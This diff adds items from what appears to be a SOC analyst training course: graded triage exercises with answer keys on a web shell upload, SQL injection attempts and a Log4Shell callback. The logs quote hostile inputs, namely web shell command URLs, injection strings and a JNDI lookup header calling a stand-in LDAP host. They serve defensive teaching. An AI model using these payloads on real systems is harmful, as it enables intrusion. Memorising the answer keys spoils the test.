+        "640",
+        "38"
+       ],
+       [
+        "01:49:20",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=whoami",
+        "200",
+        "118",
+        "96"
+       ],
+       [
+        "01:50:03",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=ipconfig+/all",
+        "200",
+        "1874",
+        "120"
+       ],
+       [
+        "01:53:10",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=net+user",
+        "200",
+        "402",
+        "88"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Sysmon, AMN-WEB-01, 01:48-01:54 UTC",
+      "h": [
+       "Time",
+       "Event",
+       "Image (PID, parent PID)",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:48:12",
+        "11 file create",
+        "w3wp.exe (PID 3844)",
+        "C:\\inetpub\\wwwroot\\uploads\\cover_resize.aspx"
+       ],
+       [
+        "01:49:20",
+        "1 process",
+        "cmd.exe (PID 5120, parent 3844 w3wp.exe)",
+        "cmd.exe /c whoami"
+       ],
+       [
+        "01:49:20",
+        "1 process",
+        "whoami.exe (PID 5136, parent 5120 cmd.exe)",
+        "whoami"
+       ],
+       [
+        "01:50:03",
+        "1 process",
+        "cmd.exe (PID 6208, parent 3844 w3wp.exe)",
+        "cmd.exe /c ipconfig /all"
+       ],
+       [
+        "01:53:10",
+        "1 process",
+        "cmd.exe (PID 7012, parent 3844 w3wp.exe)",
+        "cmd.exe /c net user"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Netflow from AMN-WEB-01, 01:00-02:00 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Destination",
+       "Port",
+       "Bytes out",
+       "Bytes in",
+       "History"
+      ],
+      "r": [
+       [
+        "01:20:14",
+        "10.50.1.21 (AMN-WEB-01)",
+        "10.50.2.5 (SQL-01)",
+        "1433",
+        "41,220",
+        "310,884",
+        "Daily, for months"
+       ],
+       [
+        "01:54:41",
+        "10.50.1.21 (AMN-WEB-01)",
+        "198.51.100.77",
+        "443",
+        "18,204",
+        "1,022,330",
+        "First connection to this address in 90 days"
+       ]
+      ]
+     }
+    ],
+    "tech_opt": [
+     "T1190 Exploit Public-Facing Application",
+     "T1595.002 Vulnerability Scanning",
+     "T1505.003 Web Shell",
+     "T1059.003 Windows Command Shell",
+     "T1110.001 Password Guessing",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "TP",
+     "escalate": true,
+     "techniques": [
+      "T1190",
+      "T1505.003",
+      "T1059.003"
+     ]
+    },
+    "why": "The upload returned 200 in MONITOR mode, so it was never blocked. 39 seconds later the dropped .aspx file was requested, w3wp.exe then spawned cmd.exe three times with commands from the URL, and AMN-WEB-01 made its first connection in 90 days to a new address. That is a web shell used after a successful upload. It would change only if the file were a known gallery component, which the commands and the egress rule out.",
+    "o": "Done when: your verdict rests on all three sources, what was asked, what was answered and what happened next, and you have ticked every technique the logs show.",
+    "help": {
+     "why": "The WAF only sees the request. A verdict on a web alert needs the response and the aftermath, and this is the class of alert where waiting costs the most.",
+     "h1": "The alert tells you what was asked. Three other tables tell you what the server did about it.",
+     "h3": "Work up the ladder from the chapter. First the WAF: what mode was the rule in, and what does that mean for the request? Then the access log: what did the server answer, and what was requested next from the same source? Then Sysmon: what did the web server process create, and what did it start? Then netflow: compare each destination with its history. Each rung the evidence reaches is a technique to tick. Decide on escalation by how far up the ladder it goes."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the last two paragraphs: what a web server process should never do, and what its outbound traffic tells you"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the parent of each new process"
+     },
+     {
+      "k": "data",
+      "block": 3,
+      "find": "the History column"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this the moment a web alert shows a request that the server accepted: they follow it through the access log, the host telemetry and the network before anything else in the queue.",
+     "job": "Record a verdict, an escalation decision and the techniques after reading all three sources.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will triage a high-severity alert and record a verdict, an escalation decision and the techniques.\nThe web log, the host's process events and the network flow each tell part of the story.\nYou build a timeline from all three."
+      },
+      {
+       "k": "where",
+       "x": "Read the access log in time order: what was asked, what was answered and how big the answer was.\nNote the time on each row.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "Read every row of the process events.\nNote the time on each row.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "Read every row of the network flow, from the first to the last.\nNote the time on each row.",
+       "on": "data:3"
+      },
+      {
+       "k": "example",
+       "x": "Invented: at 14:00:05 a sign-in succeeds in an app log, at 14:00:09 a database logs one slow query, and at 14:01:20 a backup job writes a file.\nWrite each fact on its own line with its time, whichever source it came from.\nPut the lines in time order."
+      },
+      {
+       "k": "you",
+       "x": "Put each fact from the three sources on one timeline, with its time.\nPick the verdict the whole timeline supports and decide on escalation.\nTick every technique the logs show, and none that they do not."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: rule IP-REP-02 matched 203.0.113.60 against its bad-reputation list, dated six months ago. The asset record says that address became the company's own CDN edge three weeks ago. The requests were ordinary page views with normal answers. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "WAF-6103",
+        "title": "Source address on a bad-reputation list",
+        "severity": "Medium",
+        "time": "2026-08-12T09:14:22Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "FP",
+       "escalate": false
+      },
+      "yes": "The title says a bad source sent traffic. The list is old and the address is now the company's own CDN, so the claim is false and the page views were normal. Nothing needs to go higher.",
+      "no": "Ask whether the claim in the title is true today. Check the age of the list against what the asset record says about that address."
+     }
+    }
+   },
+   {
+    "n": 5,
+    "kind": "verdict",
+    "pts": 10,
+    "t": "Triage WAF-2211 and submit your verdict, whether to escalate, and the techniques.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2211",
+       "title": "SQL injection pattern in a query string",
+       "severity": "Medium",
+       "time": "2026-08-05T02:30:11Z",
+       "source": "WAF",
+       "host": "AMN-WEB-02",
+       "user": "-",
+       "tenant": "amn",
+       "fields": {
+        "rule": "SQLI-GENERIC-02",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "requests_in_alert": "4",
+        "source_ip": "192.0.2.131"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "nginx access log, AMN-WEB-02, 02:30-02:34 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "02:30:11",
+        "192.0.2.131",
+        "GET",
+        "/article?id=1' OR '1'='1",
+        "400",
+        "312",
+        "8"
+       ],
+       [
+        "02:30:25",
+        "192.0.2.131",
+        "GET",
+        "/article?id=1 OR 1=1--",
+        "400",
+        "312",
+        "7"
+       ],
+       [
+        "02:30:41",
+        "192.0.2.131",
+        "GET",
+        "/article?id=1 UNION SELECT NULL--",
+        "400",
+        "312",
+        "8"
+       ],
+       [
+        "02:33:50",
+        "192.0.2.131",
+        "GET",
+        "/article?id=1'--",
+        "400",
+        "312",
+        "7"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "What happened on AMN-WEB-02 afterwards",
+      "md": "02:25-02:45: the Tomcat process (PID 1182) created no child processes. Netflow: no new destinations from this host. There are no further requests from 192.0.2.131 after 02:33:50."
+     },
+     {
+      "type": "text",
+      "title": "CMDB extract",
+      "md": "AMN-WEB-01: Windows Server, IIS, ASP.NET news portal and gallery upload API. AMN-WEB-02: Linux, nginx in front of Tomcat (Java), article search and media search. No Struts, no PHP, no WordPress on either server."
+     }
+    ],
+    "tech_opt": [
+     "T1190 Exploit Public-Facing Application",
+     "T1595.002 Vulnerability Scanning",
+     "T1505.003 Web Shell",
+     "T1059.003 Windows Command Shell",
+     "T1110.001 Password Guessing",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "TP",
+     "escalate": false,
+     "techniques": [
+      "T1190"
+     ]
+    },
+    "why": "This is a real injection attempt against a page that takes an id parameter, so the target is applicable. The WAF only monitors, but the application answered 400 every time with the same small body, no process was created and nothing left the server. It failed, so it is a true positive that does not need escalation. It would change if any request returned 200 with an unusual size, or the server started a process or a new connection.",
+    "o": "Done when: your verdict separates what was attempted from what was achieved, and your escalation choice matches what was achieved.",
+    "help": {
+     "why": "Most real attacks on a public site fail. Recording them correctly without escalating each one keeps Incident Response for the ones that worked.",
+     "h1": "Two separate questions here: was this a real attack on a real target, and did it get anywhere?",
+     "h3": "First applicability: does this page take the input being attacked, and does the server run something the attack could work on? Use the CMDB extract. Then outcome: read every status code and byte count in the access log and compare the rows with each other. Then aftermath: child processes, new destinations, later requests. The verdict answers the first question. The escalation answers the second. They do not have to move together."
+    },
+    "src": [
+     {
+      "k": "data",
+      "block": 1,
+      "find": "Status and Bytes out on all four rows"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "processes, destinations and later requests"
+     },
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the response-code heuristics in the second paragraph"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this many times a week: an attack was aimed at a page, and the job is to record whether it got anywhere before deciding who needs to hear about it.",
+     "job": "Record a verdict, an escalation decision and the techniques for the alert on the search server.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will triage a web alert and record a verdict, an escalation decision and the techniques.\nThe log, a note on what happened afterwards and the asset record are the three places to read."
+      },
+      {
+       "k": "where",
+       "x": "Read `Status` and `Bytes out` on every row, then the `URI` column.\nCompare the rows with each other before you compare them with anything else.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "This block says what the server did after the requests.\nRead every line of it.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "The asset record says what each server runs.\nCheck that the target fits the software before you judge the attempt.",
+       "on": "data:3"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a request carries the text '; id' after a host name at /ping?host=.\nWrite what was attempted: a command run after the ping.\nWrite what the answer shows was achieved, and what the host did afterwards.\nKeep the three lines apart: attempt, answer, effect."
+      },
+      {
+       "k": "you",
+       "x": "Write what was attempted, and what each row's answer shows was achieved.\nThen read what the server did afterwards and note what that adds.\nPick the verdict and the escalation decision that match what was achieved, and tick only the techniques the evidence supports."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: the CMS on CMS-WEB-03 sends POST /api/update-check with the string ' OR 1=1 -- in a test field, from its own address 10.50.4.60. The CMS vendor's ticket VT-3380 says release 4.2 does this and 4.3 fixes it; CMS-WEB-03 runs 4.2. Answers were 200, usual size. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "WAF-6104",
+        "title": "SQL-looking string in an update request",
+        "severity": "Medium",
+        "time": "2026-08-12T02:48:15Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "BTP",
+       "escalate": false
+      },
+      "yes": "The string is real, so the rule was right. But the host sends it from its own address, as the vendor's ticket says release 4.2 does, so it was expected and needs no escalation.",
+      "no": "Ask whether the string was sent, then who sent it and whether that is a known behaviour. Look at the source address and the version."
+     }
+    }
+   },
+   {
+    "n": 6,
+    "kind": "verdict",
+    "pts": 14,
+    "t": "Triage WAF-2216 and submit your verdict, whether to escalate, and the techniques.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2216",
+       "title": "JNDI lookup string in a request header",
+       "severity": "High",
+       "time": "2026-08-05T03:12:40Z",
+       "source": "WAF",
+       "host": "AMN-WEB-02",
+       "user": "-",
+       "tenant": "amn",
+       "fields": {
+        "rule": "JNDI-LOOKUP-01",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "header": "User-Agent: ${jndi:ldap://ldap-cb.example:1389/a}",
+        "uri": "GET /search?q=nba+scores",
+        "source_ip": "192.0.2.88"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "nginx access log, AMN-WEB-02, 03:12 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "03:12:40",
+        "192.0.2.88",
+        "GET",
+        "/search?q=nba+scores",
+        "200",
+        "8412",
+        "1204"
+       ],
+       [
+        "03:12:55",
+        "192.0.2.88",
+        "GET",
+        "/search?q=nba",
+        "200",
+        "8380",
+        "61"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Netflow from AMN-WEB-02, 03:00-03:30 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Destination",
+       "Port",
+       "Bytes out",
+       "Bytes in",
+       "History"
+      ],
+      "r": [
+       [
+        "03:05:02",
+        "10.50.1.22 (AMN-WEB-02)",
+        "10.50.2.8 (DB-02)",
+        "5432",
+        "22,016",
+        "190,442",
+        "Daily, for months"
+       ],
+       [
+        "03:12:41",
+        "10.50.1.22 (AMN-WEB-02)",
+        "203.0.113.91",
+        "1389",
+        "412",
+        "96",
+        "First connection to this address in 90 days"
+       ]
+      ]
+     },
+     {
+      "type": "log",
+      "title": "Resolver log",
+      "lines": [
+       "2026-08-05T03:12:41Z 10.50.1.22 A ldap-cb.example -> 203.0.113.91"
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Software on AMN-WEB-02",
+      "md": "The search service runs on Java 11 with Apache Log4j 2.14.1, taken from last month's software bill of materials. The vulnerability register lists CVE-2021-44228 (Log4Shell) as open on this service: Log4j 2 versions before 2.15.0 act on JNDI lookup strings in the text they log. The Tomcat process (PID 1182) created no child processes between 03:10 and 03:20."
+     }
+    ],
+    "tech_opt": [
+     "T1190 Exploit Public-Facing Application",
+     "T1595.002 Vulnerability Scanning",
+     "T1505.003 Web Shell",
+     "T1059.003 Windows Command Shell",
+     "T1110.001 Password Guessing",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "TP",
+     "escalate": true,
+     "techniques": [
+      "T1190"
+     ]
+    },
+    "why": "The request itself returned 200 like any search, which hides the point. The server runs a Log4j version that resolves lookups, the lookup took 1.2 seconds against 61 ms for a normal search, and AMN-WEB-02 resolved ldap-cb.example and connected to it on port 1389 one second later, a destination it had never used. The vulnerable logger made the callback. It would change if there were no resolver query or connection, or the version were patched.",
+    "o": "Done when: your verdict accounts for the software on the server and for what the server did in the second after the request.",
+    "help": {
+     "why": "Some exploits leave a normal-looking response. The only sign is what the server does next, so the aftermath check cannot be skipped on a 200.",
+     "h1": "Read every block before you judge the status code, and put what you find in time order.",
+     "h3": "Ask the chapter's two questions for this kind of string. Is anything on this path able to act on it? Check the software note. Did a second stage follow? Line up the times: the request in the access log, the resolver log and the netflow rows, and compare the name in the header with the name the server looked up. Compare the time taken on the two requests. If the server acted on the string, the attempt worked, whatever the status code says."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the passage on Log4j-shaped events and egress from the web tier"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "each row of the table, with its time"
+     },
+     {
+      "k": "data",
+      "block": 4,
+      "find": "the whole software note"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when an exploit string that the whole internet sprays lands on a server that might really be vulnerable: they check the software, then look for the server calling out.",
+     "job": "Record a verdict, an escalation decision and the techniques for the alert with the lookup string in a header.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will triage an alert for a string that every public server sees, and decide whether it matters here.\nFive blocks are on screen: read all of them.\nPut what they show in time order."
+      },
+      {
+       "k": "where",
+       "x": "This block describes the software on the server that took the request.\nRead all of it.",
+       "on": "data:4"
+      },
+      {
+       "k": "where",
+       "x": "The flow lists the connections the server made.\nRead every column of every row, and compare each row's time with the time of the request.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "The resolver log lists names the server looked up, with a time on each.\nRead it beside the flow rows.",
+       "on": "data:3"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a rule fires at 11:00:00 on a request to /export, and the answer is 40 MB.\nOne block is the access log. Another is a list of staff accounts with the date each last signed in.\nWrite one line from each block, with its time or date, then say what each adds."
+      },
+      {
+       "k": "you",
+       "x": "Write the string and where it sits, then check each of the other blocks for something that follows from it.\nPlace every fact on a timeline starting at the request.\nPick the verdict the timeline supports, decide on escalation, and tick only techniques the evidence shows."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: rule XSS-REFLECT-03 matched a script tag in a search on PORTAL-WEB-02 from 192.0.2.150. The WAF records requests only, and the web server's access log for that hour was lost in a rotation fault. No process or flow data shows anything unusual. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "WAF-6101",
+        "title": "Script tag in a query string",
+        "severity": "Medium",
+        "time": "2026-08-11T21:05:40Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "IND",
+       "escalate": true
+      },
+      "yes": "The request was real, but the only record of the answer is gone, so nothing shows whether the script ran or was refused. The evidence cannot decide, and the web team can say whether the log can be recovered.",
+      "no": "List what the facts prove and what they leave open. Ask whether any record shows what the server answered."
+     }
+    }
+   },
+   {
+    "n": 7,
+    "kind": "fill",
+    "pts": 8,
+    "t": "Reconstruct the successful exploitation of AMN-WEB-01 from the logs. Give each value as the logs print it, and the gap as a whole number of seconds.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2207",
+       "title": "Server-side script extension in an upload body",
+       "severity": "High",
+       "time": "2026-08-05T01:48:12Z",
+       "source": "WAF",
+       "host": "AMN-WEB-01",
+       "user": "-",
+       "tenant": "amn",
+       "fields": {
+        "rule": "UPLOAD-SCRIPT-01",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "uri": "POST /api/gallery/upload",
+        "uploaded_filename": "cover_resize.aspx",
+        "source_ip": "203.0.113.45"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "IIS access log, AMN-WEB-01, 01:48-01:54 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "01:48:12",
+        "203.0.113.45",
+        "POST",
+        "/api/gallery/upload",
+        "200",
+        "87",
+        "412"
+       ],
+       [
+        "01:48:51",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx",
+        "200",
+        "640",
+        "38"
+       ],
+       [
+        "01:49:20",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=whoami",
+        "200",
+        "118",
+        "96"
+       ],
+       [
+        "01:50:03",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=ipconfig+/all",
+        "200",
+        "1874",
+        "120"
+       ],
+       [
+        "01:53:10",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=net+user",
+        "200",
+        "402",
+        "88"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Sysmon, AMN-WEB-01, 01:48-01:54 UTC",
+      "h": [
+       "Time",
+       "Event",
+       "Image (PID, parent PID)",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:48:12",
+        "11 file create",
+        "w3wp.exe (PID 3844)",
+        "C:\\inetpub\\wwwroot\\uploads\\cover_resize.aspx"
+       ],
+       [
+        "01:49:20",
+        "1 process",
+        "cmd.exe (PID 5120, parent 3844 w3wp.exe)",
+        "cmd.exe /c whoami"
+       ],
+       [
+        "01:49:20",
+        "1 process",
+        "whoami.exe (PID 5136, parent 5120 cmd.exe)",
+        "whoami"
+       ],
+       [
+        "01:50:03",
+        "1 process",
+        "cmd.exe (PID 6208, parent 3844 w3wp.exe)",
+        "cmd.exe /c ipconfig /all"
+       ],
+       [
+        "01:53:10",
+        "1 process",
+        "cmd.exe (PID 7012, parent 3844 w3wp.exe)",
+        "cmd.exe /c net user"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Netflow from AMN-WEB-01, 01:00-02:00 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Destination",
+       "Port",
+       "Bytes out",
+       "Bytes in",
+       "History"
+      ],
+      "r": [
+       [
+        "01:20:14",
+        "10.50.1.21 (AMN-WEB-01)",
+        "10.50.2.5 (SQL-01)",
+        "1433",
+        "41,220",
+        "310,884",
+        "Daily, for months"
+       ],
+       [
+        "01:54:41",
+        "10.50.1.21 (AMN-WEB-01)",
+        "198.51.100.77",
+        "443",
+        "18,204",
+        "1,022,330",
+        "First connection to this address in 90 days"
+       ]
+      ]
+     }
+    ],
+    "fields": [
+     {
+      "label": "File dropped in the web root",
+      "ans": "cover_resize.aspx",
+      "accept": [
+       "/uploads/cover_resize.aspx",
+       "uploads/cover_resize.aspx",
+       "\\uploads\\cover_resize.aspx",
+       "uploads\\cover_resize.aspx",
+       "C:\\inetpub\\wwwroot\\uploads\\cover_resize.aspx",
+       "C:/inetpub/wwwroot/uploads/cover_resize.aspx"
+      ]
+     },
+     {
+      "label": "Parent process of the three cmd.exe shells",
+      "ans": "w3wp.exe",
+      "accept": [
+       "w3wp",
+       "w3wp.exe (PID 3844)",
+       "w3wp.exe PID 3844",
+       "w3wp (PID 3844)",
+       "3844 w3wp.exe",
+       "w3wp.exe (3844)",
+       "w3wp.exe 3844"
+      ]
+     },
+     {
+      "label": "First command run through the file",
+      "ans": "whoami",
+      "accept": [
+       "cmd.exe /c whoami",
+       "whoami.exe",
+       "cmd /c whoami",
+       "/c whoami",
+       "c=whoami",
+       "?c=whoami"
+      ]
+     },
+     {
+      "label": "First-ever outbound destination",
+      "ans": "198.51.100.77",
+      "accept": [
+       "198.51.100.77:443",
+       "198.51.100.77 443",
+       "198.51.100.77 port 443",
+       "198.51.100.77 on port 443",
+       "198.51.100.77 (443)"
+      ]
+     },
+     {
+      "label": "Seconds from the upload to the first request for the file",
+      "ans": "39",
+      "accept": [
+       "39 seconds",
+       "39s",
+       "39 sec",
+       "39 secs",
+       "39 s",
+       "39sec",
+       "39 second"
+      ]
+     }
+    ],
+    "why": "The upload and the file create are at 01:48:12 and the first GET of the file is at 01:48:51, 39 seconds later. The commands came from w3wp.exe, the first being whoami at 01:49:20, and the only new destination is 198.51.100.77 at 01:54:41.",
+    "o": "Done when: the five facts of the timeline are filled in from the logs, each one traceable to a row.",
+    "help": {
+     "why": "Incident Response acts on a timeline. Each value you give here is one they will check against the same logs.",
+     "h1": "Each field is answered by one row in one table. Find the row before you type.",
+     "h3": "Take the fields in order. The file: find the file-create event and read its path. The spawning process: read the parent on the process-create rows. The first command: take the earliest process-create row and read its command line. The destination: find the netflow row whose history is new. The gap: subtract the time of the request that put the file there from the time of the first request for it."
+    },
+    "src": [
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the file create row and the parent PID on each process row"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the times of the first two rows"
+     },
+     {
+      "k": "data",
+      "block": 3,
+      "find": "the History column"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this before escalating an intrusion: they pull the handful of exact values that Incident Response will check first, each from the log row that holds it.",
+     "job": "Fill in the five facts of the timeline from the logs, each exactly as the logs print it.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will rebuild a timeline by copying five facts from the logs.\nFour are names or values to copy, and one is a gap in seconds that you work out.\nAt the end every box can be traced to a row."
+      },
+      {
+       "k": "where",
+       "x": "Read every row of the process events.\nCopy names as the table prints them.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "Read the access log row by row and note the time on each.\nWork out which two rows the gap in your last box lies between.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "Read every row of the network flow, and every column.\nCopy the address exactly as the table prints it.",
+       "on": "data:3"
+      },
+      {
+       "k": "example",
+       "x": "Invented log row: 22:10:04 wrote /srv/app/tmp/x.php, owner www.\nEach label wants one thing from a row: the file, the owner or the time.\nCopy that one thing as printed, and leave the rest."
+      },
+      {
+       "k": "you",
+       "x": "Take the boxes in order and find the row that answers each label.\nCopy names and addresses exactly as they are printed.\nFor the gap, subtract the earlier time from the later one and type the seconds as a number."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on this other log. Copy the name of the file that was written, and the first command run through it, as the log prints them.",
+      "data": {
+       "type": "log",
+       "title": "Practice log, CRM-WEB-03 (UTC)",
+       "lines": [
+        "10:31:07 wrote /srv/up/inv.php",
+        "10:31:44 GET /up/inv.php?x=uname",
+        "10:31:44 sh -c uname, parent 771"
+       ]
+      },
+      "fields": [
+       {
+        "label": "File written",
+        "key": "inv.php",
+        "also": [
+         "/srv/up/inv.php",
+         "srv/up/inv.php",
+         "/up/inv.php",
+         "up/inv.php"
+        ]
+       },
+       {
+        "label": "First command run through the file",
+        "key": "uname",
+        "also": [
+         "sh -c uname",
+         "x=uname",
+         "?x=uname",
+         "uname command"
+        ]
+       }
+      ],
+      "yes": "The first line writes inv.php. The next line requests it with x=uname, and the third shows sh running uname, so the first command is uname.",
+      "no": "Find the line that writes a file and copy its name as printed. Then find the first line where a command is run through that file, and copy the command."
+     }
+    }
+   },
+   {
+    "n": 8,
+    "kind": "pick",
+    "pts": 7,
+    "t": "What do you do with cover_resize.aspx on AMN-WEB-01?",
+    "data": [
+     {
+      "type": "text",
+      "title": "State of AMN-WEB-01",
+      "md": "The file is still in the web root. The upload endpoint is still reachable and the WAF rule is still in MONITOR mode. IR has not yet been told."
+     }
+    ],
+    "opt": [
+     "Delete the file straight away so the attacker cannot use it again, then tell IR what you removed",
+     "Hash it, keep a copy and the logs, and escalate so IR decides on removal and on closing the upload path",
+     "Leave it untouched and watch the access log for an hour to learn what the attacker does next, then escalate with a fuller picture",
+     "Reboot the server so w3wp.exe and anything it started stops, then escalate once it is back up",
+     "Request the file yourself from your laptop with a harmless command to confirm what it does before you escalate"
+    ],
+    "ans": 1,
+    "why": "Deleting destroys evidence, tips the attacker and leaves the upload path open, so the same file can be dropped again. Watching first is the other tempting move: the chapter says this is the one web alert where you move immediately and do not watch it grow, and every minute is another command. A reboot loses what is in memory and changes nothing about the file or the way in. Requesting the file runs the attacker's code and adds your own lines to the evidence. Hash and preserve first, then escalate so IR can contain and remove it properly.",
+    "o": "Done when: you have chosen the action that keeps the evidence and leaves the decision on removal with the right team.",
+    "help": {
+     "why": "The first thing done to a malicious file decides whether the case can be proved and whether the attacker learns they have been seen.",
+     "h1": "Think about what each option does to the evidence, to the attacker, and to the way the file got there.",
+     "h3": "Test each option against three questions. After this action, can anyone still prove what the file was? Does the attacker find out they were noticed? Can the same thing simply happen again by the same route?"
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Common failure modes",
+      "find": "the whole section"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "what is still open on the server and who has not been told"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this in the minutes after finding an attacker's file on a server, when the urge to tidy up is strongest and the evidence is most fragile.",
+     "job": "Choose what to do about the file that is still on the live server.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will choose what to do about a suspicious file that is still on a live server.\nFive options are on offer, and each is something a real analyst might do.\nAt the end you have a first move you could defend afterwards."
+      },
+      {
+       "k": "where",
+       "x": "`State of AMN-WEB-01` lists what is still in place and who has been told.\nRead it for what could happen next if nothing is done.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Read the whole list of common failure modes.\nThen decide which of them bear on this situation.",
+       "on": "reading:Common failure modes"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a colleague asks you to clear a folder of old exports on a file server.\nBeside each choice, write what it changes on the server and whether that could be undone.\nThen say which of them you could fully take back."
+      },
+      {
+       "k": "you",
+       "x": "Read each option and write beside it what it changes on the server and what could not be undone.\nChoose the move you could defend afterwards."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "A different case. While closing an alert you notice that the data team's nightly export copies customer files to a share any employee can open. It runs again in two hours. What is your next move?",
+      "opt": [
+       "Open the share's permissions yourself and limit it to the data team, then tell them what you changed",
+       "Tell the data team what you saw, and pause the export in the scheduler yourself until they answer",
+       "Tell the data team now what you saw, which share and when it next runs, and note it in the ticket",
+       "Ask a colleague on the shift whether they have seen this before and take no other step until they answer"
+      ],
+      "key": 2,
+      "yes": "Changing the share or pausing the job alters things the data team runs and may break work you cannot see. Telling the team what you saw changes nothing and loses nothing.",
+      "no": "For each move ask what it changes and whether it could be undone. Then ask which move changes nothing and still gets the facts to the team that runs the job."
+     }
+    }
+   },
+   {
+    "n": 9,
+    "kind": "write",
+    "pts": 10,
+    "min_words": 60,
+    "t": "Write the escalation packet for IR on the event on AMN-WEB-01. Give your verdict by its name or code, a timeline in UTC (the upload and the WAF mode that let it through, the file, the web server process that started the shells, the address the server then connected to), the state of the evidence, and what you ask IR to do. Name each thing as the logs print it.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2207",
+       "title": "Server-side script extension in an upload body",
+       "severity": "High",
+       "time": "2026-08-05T01:48:12Z",
+       "source": "WAF",
+       "host": "AMN-WEB-01",
+       "user": "-",
+       "tenant": "amn",
+       "fields": {
+        "rule": "UPLOAD-SCRIPT-01",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "uri": "POST /api/gallery/upload",
+        "uploaded_filename": "cover_resize.aspx",
+        "source_ip": "203.0.113.45"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "IIS access log, AMN-WEB-01, 01:48-01:54 UTC",
